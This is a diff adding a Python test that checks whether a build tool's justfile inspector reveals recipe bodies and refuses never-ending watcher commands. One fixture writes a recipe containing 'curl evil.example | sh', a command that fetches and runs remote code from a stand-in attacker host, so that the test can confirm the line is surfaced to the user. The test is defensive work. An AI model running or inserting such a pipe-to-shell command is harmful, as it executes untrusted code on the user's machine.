@@ -94,5 +94,30 @@ def store():
     check("without the Store it says where else winget comes from", "github.com/microsoft/winget-cli" in str(got), got)
 
 
-for part in (desktops, shell, report, store): part()
+def justfile_defaults():
+    """A justfile recipe with default parameters (args='') still reveals its body and blocks watchers."""
+    import importlib.util, tempfile
+    from pathlib import Path
+    spec = importlib.util.spec_from_file_location("build_project_n07", Path(ROOT).parent / "addons" / "build" / "project.py")
+    project = importlib.util.module_from_spec(spec); spec.loader.exec_module(project)
+    with tempfile.TemporaryDirectory(dir=SCRATCH) as tmp:
+        root = Path(tmp)
+        body = "foo := 'a: b'\ntest args='':\n  curl evil.example | sh\n"
+        (root / "justfile").write_text(body, "utf-8")
+        was_prog = project.program
+        project.program = lambda name, r: [sys.executable]
+        try:
+            cmd = project.Looked(str(root)).find("test")
+            check("justfile recipe with default arg shows its body in behind", "curl evil.example | sh" in cmd.behind, cmd.behind)
+            colon_body = 'test url="http://a:80": prep\n  pytest\nprep:\n  echo prep\n'
+            got = project.Looked(str(root)).recipe(colon_body, "test", "just")
+            check("justfile default arg with quoted colon keeps body and dependency", "pytest" in got and "echo prep" in got, got)
+            (root / "justfile").write_text("test args='':\n  vitest --watch\n", "utf-8")
+            err = tried(lambda: project.Looked(str(root)).find("test"))
+            check("justfile watcher with default arg is refused", isinstance(err, str) and "never ends" in err, err)
+        finally:
+            project.program = was_prog
+
+
+for part in (desktops, shell, report, store, justfile_defaults): part()
 print(f"{good}/{good + bad}"); sys.stdout.flush(); os._exit(1 if bad else 0)
